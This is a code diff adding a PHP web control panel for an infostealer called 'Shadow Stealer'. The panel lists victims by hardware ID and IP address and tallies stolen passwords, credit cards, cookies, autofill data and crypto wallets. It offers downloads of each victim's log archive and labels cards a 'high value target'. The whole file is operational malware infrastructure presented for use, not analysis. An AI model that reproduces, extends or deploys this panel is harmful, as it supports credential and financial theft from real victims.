@@ -1,0 +1,913 @@
+<?php                                                                                                                                                                                                             
+declare(strict_types=1);                                                                                                                                                                                          
+session_start([                                                                                                                                                                                                   
+    'cookie_httponly' => true,                                                                                                                                                                                    
+    'cookie_secure' => false,                                                                                                                                                                                     
+    'cookie_samesite' => 'Strict'                                                                                                                                                                                 
+]);
+
+class AuthSystem {
+    public static function isAuthenticated(): bool {
+        return isset($_SESSION['authenticated']) && $_SESSION['authenticated'] === true;
+    }
+    
+    public static function requireAuth(): void {
+        if (!self::isAuthenticated()) {
+            header('Location: login.php');
+            exit;
+        }
+    }
+    
+    public static function logout(): void {
+        $_SESSION = [];
+        session_destroy();
+        header('Location: login.php');
+        exit;
+    }
+}
+
+// Обработка выхода
+if (isset($_GET['logout'])) {
+    AuthSystem::logout();
+}
+
+AuthSystem::requireAuth();
+
+$dbPath = __DIR__ . '/storage/db.json';
+$uploadDir = __DIR__ . '/storage/uploads/';
+$db = [];
+
+// Генерация CSRF-токена
+if (empty($_SESSION['csrf_token'])) {
+    $_SESSION['csrf_token'] = bin2hex(random_bytes(32));
+}
+
+// Handle Скачивание
+if (isset($_GET['download'])) {
+    $filename = basename($_GET['download']);
+    $filepath = realpath($uploadDir . $filename);
+    
+    // Проверка что файл находится в разрешенной директории
+    if ($filepath && strpos($filepath, realpath($uploadDir)) === 0 && is_file($filepath)) {
+        header('Content-Description: File Transfer');
+        header('Content-Type: application/octet-stream');
+        header("Content-Disposition: attachment; filename=\"$filename\"");
+        header('Content-Length: ' . filesize($filepath));
+        readfile($filepath);
+        exit;
+    } else {
+        http_response_code(404);
+        echo "File not found.";
+        exit;
+    }
+}
+
+// Скачивание DB
+if (file_exists($dbPath)) {
+    $json = file_get_contents($dbPath);
+    $db = json_decode($json, true) ?? [];
+}
+
+// Handle deletion
+if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['delete_hwid'])) {
+    // CSRF защита
+    if (!isset($_POST['csrf_token']) || $_POST['csrf_token'] !== $_SESSION['csrf_token']) {
+        http_response_code(403);
+        exit('Invalid CSRF token');
+    }
+
+    $hwid = $_POST['delete_hwid'];
+    if (isset($db[$hwid])) {
+        $file = $uploadDir . $db[$hwid]['filename'];
+        
+        // Дополнительная проверка принадлежности файла
+        if (file_exists($file) && strpos(realpath($file), realpath($uploadDir)) === 0) {
+            unlink($file);
+        }
+        
+        unset($db[$hwid]);
+        file_put_contents($dbPath, json_encode($db, JSON_PRETTY_PRINT));
+        header('Location: index.php');
+        exit;
+    }
+}
+
+// Статистика
+$stats = [
+    'total' => count($db),
+    'today' => 0,
+    'passwords' => 0,
+    'creditcards' => 0,
+    'cookies' => 0,
+    'autofill' => 0,
+    'wallets' => 0,
+    'last_24h' => 0
+];
+
+// Сбор данных для графика активности
+$hourlyData = array_fill(0, 24, 0);
+$now = time();
+$last24h = $now - 86400;
+
+foreach ($db as $entry) {
+    $hour = (int)date('H', $entry['timestamp']);
+    $hourlyData[$hour]++;
+    
+    // Статистика за сегодня
+    if ($entry['timestamp'] > ($now - 86400)) {
+        $stats['today']++;
+    }
+    
+    // Статистика за последние 24 часа
+    if ($entry['timestamp'] > $last24h) {
+        $stats['last_24h']++;
+    }
+    
+    // Суммирование данных
+    if (isset($entry['counts'])) {
+        $stats['passwords'] += $entry['counts']['Passwords'] ?? 0;
+        $stats['creditcards'] += $entry['counts']['CreditCards'] ?? 0;
+        $stats['cookies'] += $entry['counts']['Cookies'] ?? 0;
+        $stats['autofill'] += $entry['counts']['AutoFill'] ?? 0;
+        $stats['wallets'] += $entry['counts']['Wallets'] ?? 0;
+    }
+}
+
+// Создаем метки для графика (последние 24 часа)
+$hourLabels = [];
+$hourValues = [];
+$currentHour = (int)date('H');
+for ($i = 0; $i < 24; $i++) {
+    $hourIndex = ($currentHour - $i + 24) % 24;
+    $hourLabels[] = ($hourIndex == $currentHour) ? 'Now' : $hourIndex . ':00';
+    $hourValues[] = $hourlyData[$hourIndex];
+}
+$hourLabels = array_reverse($hourLabels);
+$hourValues = array_reverse($hourValues);
+
+// Сортировка новых
+uasort($db, fn($a, $b) => $b['timestamp'] <=> $a['timestamp']);
+?>
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Upload Panel | Shadow Stealer</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+    <style>
+        :root {
+            --primary: #6366f1;
+            --primary-dark: #4f46e5;
+            --secondary: #8b5cf6;
+            --accent: #ec4899;
+            --neon: #00f7ff;
+            --light: #f8fafc;
+            --dark: #0f172a;
+            --glass: rgba(30, 30, 60, 0.25);
+            --glass-border: rgba(255, 255, 255, 0.15);
+            --glass-hover: rgba(255, 255, 255, 0.12);
+            --shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.25);
+            --transition: all 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            --transition-slow: all 0.8s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            --transition-fast: all 0.2s ease-out;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background: radial-gradient(circle at top left, #0c1226, #0a0e1a, #050714);
+            color: var(--light);
+            overflow-x: hidden;
+            position: relative;
+            padding: 2rem;
+        }
+
+        /* Упрощенный фон */
+        .grid-lines {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: 
+                linear-gradient(to right, rgba(99, 102, 241, 0.05) 1px, transparent 1px),
+                linear-gradient(to bottom, rgba(99, 102, 241, 0.05) 1px, transparent 1px);
+            background-size: 40px 40px;
+            z-index: -1;
+            opacity: 0.3;
+        }
+
+        /* Header */
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 2rem;
+            padding: 1.5rem 2rem;
+            background: var(--glass);
+            backdrop-filter: blur(25px);
+            border: 1px solid var(--glass-border);
+            border-radius: 24px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.3);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .logo-container {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .glowing-logo {
+            position: relative;
+            width: 60px;
+            height: 60px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .logo-core {
+            position: relative;
+            width: 40px;
+            height: 40px;
+            background: radial-gradient(circle, var(--primary), var(--accent));
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 0 20px rgba(99, 102, 241, 0.6);
+            z-index: 2;
+        }
+
+        .syringe-icon {
+            font-size: 1.8rem;
+            color: white;
+            filter: drop-shadow(0 0 5px rgba(0, 247, 255, 0.7));
+            position: relative;
+            z-index: 3;
+            animation: syringeFloat 3s infinite ease-in-out;
+        }
+
+        .syringe-drop {
+            position: absolute;
+            width: 6px;
+            height: 6px;
+            background: var(--neon);
+            border-radius: 50%;
+            bottom: -15px;
+            animation: dropFall 3s infinite ease-in-out;
+            filter: drop-shadow(0 0 4px rgba(0, 247, 255, 0.7));
+        }
+
+        .logo-halo {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            background: radial-gradient(circle, rgba(99, 102, 241, 0.3), transparent 70%);
+            animation: glow 3s infinite alternate;
+        }
+
+        .header h1 {
+            font-size: 2rem;
+            font-weight: 800;
+            letter-spacing: 1.5px;
+            background: linear-gradient(90deg, var(--primary), var(--accent), var(--neon));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-shadow: 0 0 10px rgba(99, 102, 241, 0.3);
+            animation: textShine 3s infinite linear;
+            background-size: 200% auto;
+        }
+
+        .header .info-bar {
+            background: rgba(99, 102, 241, 0.15);
+            padding: 0.7rem 1.5rem;
+            border-radius: 16px;
+            font-size: 1rem;
+            font-weight: 500;
+            display: flex;
+            gap: 1.5rem;
+            align-items: center;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(99, 102, 241, 0.2);
+        }
+
+        .header .info-bar i {
+            font-size: 1.3rem;
+            color: var(--primary);
+        }
+
+        /* Кнопка выхода */
+        .logout-btn {
+            padding: 0.5rem 1rem;
+            background: rgba(239, 68, 68, 0.15);
+            color: #fecaca;
+            border-radius: 12px;
+            text-decoration: none;
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            transition: var(--transition);
+            border: 1px solid rgba(239, 68, 68, 0.3);
+        }
+
+        .logout-btn:hover {
+            background: rgba(239, 68, 68, 0.25);
+            transform: translateY(-2px);
+        }
+
+        /* Статистика */
+        .stats-container {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(240px, 1fr));
+            gap: 1.5rem;
+            margin-bottom: 2.5rem;
+        }
+
+        .stat-card {
+            background: var(--glass);
+            backdrop-filter: blur(10px);
+            border: 1px solid var(--glass-border);
+            border-radius: 20px;
+            padding: 1.5rem;
+            display: flex;
+            flex-direction: column;
+            transition: var(--transition);
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.2);
+        }
+
+        .stat-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 12px 25px rgba(0, 0, 0, 0.3);
+            border-color: rgba(99, 102, 241, 0.3);
+        }
+
+        .stat-header {
+            display: flex;
+            align-items: center;
+            gap: 0.8rem;
+            margin-bottom: 1rem;
+        }
+
+        .stat-icon {
+            width: 50px;
+            height: 50px;
+            border-radius: 14px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.5rem;
+            background: rgba(99, 102, 241, 0.15);
+        }
+
+        .stat-title {
+            font-size: 1rem;
+            color: #94a3b8;
+        }
+
+        .stat-value {
+            font-size: 2.2rem;
+            font-weight: 700;
+            margin: 0.5rem 0;
+            background: linear-gradient(90deg, var(--primary), var(--accent));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .stat-trend {
+            font-size: 0.9rem;
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            color: #94a3b8;
+        }
+
+        .trend-up {
+            color: #10b981;
+        }
+
+        .trend-down {
+            color: #ef4444;
+        }
+
+        /* График */
+        .chart-container {
+            background: var(--glass);
+            backdrop-filter: blur(10px);
+            border: 1px solid var(--glass-border);
+            border-radius: 20px;
+            padding: 1.5rem;
+            margin-bottom: 2.5rem;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.2);
+            height: 300px;
+        }
+
+        /* Main container */
+        .main-container {
+            background: var(--glass);
+            backdrop-filter: blur(25px);
+            border: 1px solid var(--glass-border);
+            border-radius: 28px;
+            padding: 2.5rem;
+            box-shadow: 0 15px 40px rgba(0, 0, 0, 0.25);
+            overflow: hidden;
+            position: relative;
+        }
+
+        .section-title {
+            font-size: 1.8rem;
+            margin-bottom: 1.5rem;
+            font-weight: 700;
+            position: relative;
+            padding-bottom: 0.5rem;
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .section-title::after {
+            content: '';
+            flex-grow: 1;
+            height: 2px;
+            background: linear-gradient(90deg, var(--primary), transparent);
+            border-radius: 2px;
+        }
+
+        /* Table styling */
+        .table-container {
+            overflow-x: auto;
+            border-radius: 20px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+            position: relative;
+        }
+
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            min-width: 1000px;
+            background: rgba(15, 23, 42, 0.4);
+            border-radius: 20px;
+            overflow: hidden;
+            position: relative;
+        }
+
+        th, td {
+            padding: 1.2rem;
+            text-align: center;
+            position: relative;
+        }
+
+        th {
+            background: linear-gradient(to bottom, rgba(99, 102, 241, 0.3), rgba(99, 102, 241, 0.15));
+            color: white;
+            font-weight: 600;
+            font-size: 0.95rem;
+            text-transform: uppercase;
+            letter-spacing: 0.8px;
+            text-shadow: 0 1px 2px rgba(0,0,0,0.2);
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        tr {
+            background: rgba(255, 255, 255, 0.03);
+            transition: var(--transition);
+        }
+
+        tr:nth-child(even) {
+            background: rgba(255, 255, 255, 0.05);
+        }
+
+        tr:hover {
+            background: rgba(99, 102, 241, 0.15);
+            transform: translateY(-3px);
+        }
+
+        td {
+            font-size: 0.95rem;
+            color: #e2e8f0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+        }
+
+        .hwid-cell {
+            max-width: 180px;
+            overflow: hidden;
+            text-overflow: ellipsis;
+            white-space: nowrap;
+            font-family: 'Orbitron', monospace;
+            font-size: 0.9rem;
+            letter-spacing: 0.5px;
+        }
+
+        /* Actions */
+        .actions {
+            display: flex;
+            justify-content: center;
+            gap: 0.8rem;
+        }
+
+        .btn {
+            padding: 0.7rem 1.2rem;
+            border-radius: 14px;
+            font-size: 0.85rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: var(--transition);
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            border: none;
+            outline: none;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .download-btn {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            text-decoration: none;
+        }
+
+        .delete-btn {
+            background: linear-gradient(135deg, #ef4444, #dc2626);
+            color: white;
+        }
+
+        .btn:hover {
+            transform: translateY(-4px);
+            box-shadow: 0 8px 25px rgba(99, 102, 241, 0.5);
+        }
+
+        /* Count badges */
+        .count-badge {
+            display: inline-block;
+            padding: 0.3rem 0.7rem;
+            border-radius: 20px;
+            font-size: 0.8rem;
+            font-weight: 600;
+            min-width: 36px;
+            text-align: center;
+        }
+
+        .passwords-badge { 
+            background: linear-gradient(135deg, rgba(16, 185, 129, 0.25), rgba(5, 150, 105, 0.3));
+            color: #6ee7b7;
+        }
+        
+        .creditcards-badge { 
+            background: linear-gradient(135deg, rgba(139, 92, 246, 0.25), rgba(109, 40, 217, 0.3));
+            color: #c4b5fd;
+        }
+        
+        .cookies-badge { 
+            background: linear-gradient(135deg, rgba(245, 158, 11, 0.25), rgba(217, 119, 6, 0.3));
+            color: #fcd34d;
+        }
+        
+        .autofill-badge { 
+            background: linear-gradient(135deg, rgba(59, 130, 246, 0.25), rgba(37, 99, 235, 0.3));
+            color: #93c5fd;
+        }
+        
+        .wallets-badge { 
+            background: linear-gradient(135deg, rgba(249, 115, 22, 0.25), rgba(217, 70, 0, 0.3));
+            color: #fdba74;
+        }
+
+        /* Footer */
+        .footer {
+            margin-top: 2.5rem;
+            text-align: center;
+            padding: 1.5rem;
+            font-size: 0.9rem;
+            color: rgba(255, 255, 255, 0.6);
+            background: var(--glass);
+            backdrop-filter: blur(25px);
+            border-radius: 24px;
+            border: 1px solid var(--glass-border);
+        }
+
+        /* Animations */
+        @keyframes glow {
+            0% {
+                opacity: 0.5;
+                box-shadow: 0 0 0 0 rgba(99, 102, 241, 0.7);
+            }
+            70% {
+                opacity: 0.8;
+                box-shadow: 0 0 0 15px rgba(99, 102, 241, 0);
+            }
+            100% {
+                opacity: 0.5;
+                box-shadow: 0 0 0 0 rgba(99, 102, 241, 0);
+            }
+        }
+
+        @keyframes syringeFloat {
+            0%, 100% { transform: translateY(0) rotate(0); }
+            25% { transform: translateY(-5px) rotate(3deg); }
+            50% { transform: translateY(0) rotate(0); }
+            75% { transform: translateY(-5px) rotate(-3deg); }
+        }
+
+        @keyframes dropFall {
+            0%, 100% { 
+                transform: translateY(0) scale(1);
+                opacity: 1;
+            }
+            50% { 
+                transform: translateY(15px) scale(0.8);
+                opacity: 0.5;
+            }
+            100% { 
+                transform: translateY(30px) scale(0);
+                opacity: 0;
+            }
+        }
+
+        @keyframes textShine {
+            to {
+                background-position: 200% center;
+            }
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .header {
+                flex-direction: column;
+                gap: 1.2rem;
+                text-align: center;
+            }
+            
+            .header .info-bar {
+                width: 100%;
+                justify-content: center;
+                flex-wrap: wrap;
+            }
+            
+            body {
+                padding: 1rem;
+            }
+            
+            .main-container {
+                padding: 1.5rem;
+            }
+            
+            th, td {
+                padding: 0.8rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Упрощенный фон -->
+    <div class="grid-lines"></div>
+    
+    <!-- Header -->
+    <div class="header">
+        <div class="logo-container">
+            <div class="glowing-logo">
+                <div class="logo-core">
+                    <i class="fas fa-syringe syringe-icon"></i>
+                    <div class="syringe-drop"></div>
+                </div>
+                <div class="logo-halo"></div>
+            </div>
+            <h1>Shadow Stealer</h1>
+        </div>
+        <div class="info-bar">
+            <i class="fas fa-database"></i>
+            <span>Total entries: <span class="count"><?= count($db) ?></span></span>
+            <i class="fas fa-clock"></i>
+            <span>Updated: <?= date('Y-m-d H:i:s') ?></span>
+            <a href="?logout=1" class="logout-btn">
+                <i class="fas fa-sign-out-alt"></i> Logout
+            </a>
+        </div>
+    </div>
+    
+    <!-- Статистика -->
+    <div class="stats-container">
+        <div class="stat-card">
+            <div class="stat-header">
+                <div class="stat-icon">
+                    <i class="fas fa-database"></i>
+                </div>
+                <div>
+                    <div class="stat-title">Total Logs</div>
+                    <div class="stat-value"><?= $stats['total'] ?></div>
+                </div>
+            </div>
+            <div class="stat-trend">
+                <i class="fas fa-arrow-up trend-up"></i>
+                <span><?= $stats['today'] ?> new today</span>
+            </div>
+        </div>
+        
+        <div class="stat-card">
+            <div class="stat-header">
+                <div class="stat-icon">
+                    <i class="fas fa-key"></i>
+                </div>
+                <div>
+                    <div class="stat-title">Passwords</div>
+                    <div class="stat-value"><?= $stats['passwords'] ?></div>
+                </div>
+            </div>
+            <div class="stat-trend">
+                <i class="fas fa-history"></i>
+                <span>Most collected</span>
+            </div>
+        </div>
+        
+        <div class="stat-card">
+            <div class="stat-header">
+                <div class="stat-icon">
+                    <i class="fas fa-credit-card"></i>
+                </div>
+                <div>
+                    <div class="stat-title">Credit Cards</div>
+                    <div class="stat-value"><?= $stats['creditcards'] ?></div>
+                </div>
+            </div>
+            <div class="stat-trend">
+                <i class="fas fa-chart-line"></i>
+                <span>High value target</span>
+            </div>
+        </div>
+        
+        <div class="stat-card">
+            <div class="stat-header">
+                <div class="stat-icon">
+                    <i class="fas fa-wallet"></i>
+                </div>
+                <div>
+                    <div class="stat-title">Wallets</div>
+                    <div class="stat-value"><?= $stats['wallets'] ?></div>
+                </div>
+            </div>
+            <div class="stat-trend">
+                <i class="fas fa-bolt"></i>
+                <span>Fastest growing</span>
+            </div>
+        </div>
+    </div>
+    
+    <!-- График активности -->
+    <div class="chart-container">
+        <canvas id="activityChart"></canvas>
+    </div>
+    
+    <!-- Main content -->
+    <div class="main-container">
+        <h2 class="section-title">
+            <i class="fas fa-table"></i>
+            DATABASE RECORDS
+        </h2>
+        <div class="table-container">
+            <table>
+                <thead>
+                    <tr>
+                        <th>HWID</th>
+                        <th>IP</th>
+                        <th>Date</th>
+                        <th>Passwords</th>
+                        <th>CreditCards</th>
+                        <th>Cookies</th>
+                        <th>AutoFill</th>
+                        <th>Wallets</th>
+                        <th>File</th>
+                        <th>Actions</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <?php foreach ($db as $hwid => $entry): ?>
+                        <tr>
+                            <td class="hwid-cell"><code><?= htmlspecialchars($hwid) ?></code></td>
+                            <td><code><?= htmlspecialchars($entry['ip']) ?></code></td>
+                            <td><?= date('Y-m-d H:i:s', $entry['timestamp']) ?></td>
+                            <td><span class="count-badge passwords-badge"><?= $entry['counts']['Passwords'] ?? 0 ?></span></td>
+                            <td><span class="count-badge creditcards-badge"><?= $entry['counts']['CreditCards'] ?? 0 ?></span></td>
+                            <td><span class="count-badge cookies-badge"><?= $entry['counts']['Cookies'] ?? 0 ?></span></td>
+                            <td><span class="count-badge autofill-badge"><?= $entry['counts']['AutoFill'] ?? 0 ?></span></td>
+                            <td><span class="count-badge wallets-badge"><?= $entry['counts']['Wallets'] ?? 0 ?></span></td>
+                            <td><?= htmlspecialchars($entry['filename']) ?></td>
+                            <td class="actions">
+                                <a href="?download=<?= urlencode($entry['filename']) ?>" class="btn download-btn">
+                                    <i class="fas fa-download"></i> Download
+                                </a>
+                                <form method="POST" style="display:inline;" onsubmit="return confirm('Are you sure you want to delete this entry?');">
+                                    <input type="hidden" name="delete_hwid" value="<?= htmlspecialchars($hwid) ?>">
+                                    <input type="hidden" name="csrf_token" value="<?= $_SESSION['csrf_token'] ?>">
+                                    <button type="submit" class="btn delete-btn">
+                                        <i class="fas fa-trash"></i> Delete
+                                    </button>
+                                </form>
+                            </td>
+                        </tr>
+                    <?php endforeach; ?>
+                </tbody>
+            </table>
+        </div>
+    </div>
+    
+    <div class="footer">
+        <p>© 2025 Shadow Stealer | Advanced Upload Panel System</p>
+    </div>
+
+    <script>
+        // График активности
+        const ctx = document.getElementById('activityChart').getContext('2d');
+        const activityChart = new Chart(ctx, {
+            type: 'bar',
+            data: {
+                labels: <?= json_encode($hourLabels) ?>,
+                datasets: [{
+                    label: 'Activity',
+                    data: <?= json_encode($hourValues) ?>,
+                    backgroundColor: 'rgba(99, 102, 241, 0.6)',
+                    borderColor: '#6366f1',
+                    borderWidth: 2,
+                    borderRadius: 8,
+                    hoverBackgroundColor: 'rgba(99, 102, 241, 0.8)',
+                }]
+            },
+            options: {
+                responsive: true,
+                maintainAspectRatio: false,
+                plugins: {
+                    legend: {
+                        display: false
+                    },
+                    tooltip: {
+                        backgroundColor: 'rgba(15, 23, 42, 0.9)',
+                        titleFont: {
+                            size: 14
+                        },
+                        bodyFont: {
+                            size: 13
+                        },
+                        padding: 12,
+                        displayColors: false,
+                        callbacks: {
+                            title: function(tooltipItems) {
+                                return tooltipItems[0].label + ' Activity';
+                            },
+                            label: function(context) {
+                                return `Entries: ${context.parsed.y}`;
+                            }
+                        }
+                    }
+                },
+                scales: {
+                    y: {
+                        beginAtZero: true,
+                        grid: {
+                            color: 'rgba(255, 255, 255, 0.05)'
+                        },
+                        ticks: {
+                            color: '#94a3b8',
+                            stepSize: 1
+                        },
+                        title: {
+                            display: true,
+                            text: 'Entries Count',
+                            color: '#94a3b8'
+                        }
+                    },
+                    x: {
+                        grid: {
+                            display: false
+                        },
+                        ticks: {
+                            color: '#94a3b8'
+                        },
+                        title: {
+                            display: true,
+                            text: 'Time (Last 24 hours)',
+                            color: '#94a3b8'
+                        }
+                    }
+                },
+                animation: {
+                    duration: 1500,
+                    easing: 'easeOutQuart'
+                }
+            }
+        });
+    </script>
+</body>
+</html>
